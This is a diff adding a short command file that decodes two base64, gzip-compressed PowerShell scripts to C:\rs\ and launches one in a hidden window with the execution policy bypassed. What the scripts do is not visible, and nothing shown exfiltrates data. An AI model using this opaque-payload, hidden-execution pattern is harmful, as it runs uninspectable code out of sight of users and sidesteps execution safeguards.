@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zb2.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICCIaOGsCA3piMi5wczEAfZPRbtMwFIbv+xSHEEgrcEOnTYJ1mwTdEJrGNmlcIK3T5NgnjdfENo5D6TYukHg0eC+O0w2ywbhx0uTkP99/zt/HcJmtDW09gi3NK9yBLcu9KHbg1GPtz+DUzLU5g00YDUfDDeA1OCyR1yghNw58oWpYGDd/DgvlC6iWIAquZ1iD0eCNhdyZCjjkqsSe5Y5X/Vg/j+2gF+85Z9xr4ZXRxw5zdKgFbicTo73SDSa9WG5Hk82pq6exjsYQU9F2sr6ev9hYxyzpzZQHNoFVRUZIkCOhA/sExqmZ0iBK3khMla6tckrPGD1wc2RcLOWrl7C283QE13DUeHbYlGVP5f1H/Q9kmx1z8hLLweAK/u4S7HqHCFxKYEyi5yJUt4D3RccgKgmpgGpeKj2HdB+iWE61kXheGdmUWEcQ/VG/96Yr5ExmhLHLDss0a1QpW8X2LoJ0D9KPu1BgadHdXFhYJZjsAtLDtwd07IZj/104Tjot4OvtTMmMKFDMTePDOFne8Ukmx9CpozRoqpBUhtClD79XfHRDSh1xbm25JM1FoYjNctq7Ngvu9O0oYhu1k+wJGqsck0NNGYz7QUKqPPDUhXG+9twPKBuhL9TCKevrtG3KVt6H1UV9u5MTSq7w7MSHLEBymTWSmurlNYYkXr/5+e3H992ECt9TwBuH7Ci7oA/owRO4gsg6M6P8mgVE8Azi8+HENNrT0Cg3MXczMiwou5ziBkkYeULx+T8YW63mn3y/8R4ECt+axZKWchfoAaTwT26R7BdoOzmj2WdawM2W7lLctGIHnABHJPkLZv90fSoEAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zb2.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zb2.ps1').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-test2.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICLgbOGsCA3RtcC5NR2RtbjQwUnUwAGVRTU/CQBC98ysmDXEhcevXDYLGVDTERAmYeCGa6TK0Rbpbd6ciIL/Mgz/Jv+DScjB62315782bN9+fX2oKUWdiXaNJ+q0TDXriRDSWabag1g2xHFqjyDnQZkog+5dwDB9wARtoPodD5BS2bf8ZM1qW4wVRAWddyGatShwZzaS5HjAxJUtrYsN4GvI7125tkMqzMNMOxO393aAfifYGYkv4AlvYNmbGP1XaasaQaRAxrcWhsLjesXz2oPZuxkEXRpSbN5IDphyEx332xGJ+hYyTESXlApmm4wIVwQM5nvjBsywJ585oAfLaWLVf8b+VdZJ3kqK2XHn+iFRpHf0RBr1eD6o0uniHYoGrpc2SlGEn97v+gsJlpqdm6cJ9DnYVyR3t8aPXEi1qzjSFriC1I8gExBqLFaMm8C1QLuD0/ODEH+UxJUvyPp6T4uo+ILXhHFmlIJ46HVHVGdQdB40fEzzMoPsBAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-test2.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-test2.ps1').Length
+XX
+ps <<XX
+Remove-Item C:\rs\out-test2.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-test2.ps1 > C:\rs\out-test2.txt 2>&1'; 'ruszylo'
+XX
